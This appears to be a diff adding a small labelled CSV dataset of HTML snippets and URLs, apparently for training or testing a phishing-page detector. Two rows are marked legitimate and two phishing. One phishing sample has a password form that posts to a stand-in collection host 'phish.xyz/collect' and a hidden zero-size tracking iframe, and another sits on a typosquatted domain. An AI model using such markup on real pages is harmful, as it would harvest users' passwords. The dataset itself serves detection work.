@@ -1,0 +1,5 @@
+html,url,label
+"<html><body><form action='https://login.microsoftonline.com'><input type='password'/></form><a href='https://support.microsoft.com'>Help</a></body></html>",https://login.microsoft.com,0
+"<html><body><form action='/login'><input type='password'/></form></body></html>",https://github.com,0
+"<html><body><form action='https://phish.xyz/collect'><input type='password'/><input type='hidden' name='id'/><iframe width='0' height='0' src='//evil.ga/track'></iframe></body></html>",https://fake-paypal.xyz,1
+"<html><body oncontextmenu='return false'><form action='#'><input type='password'/></form><a href='#'>Link</a><a href='#'>Link</a></body></html>",https://g00gle.work,1
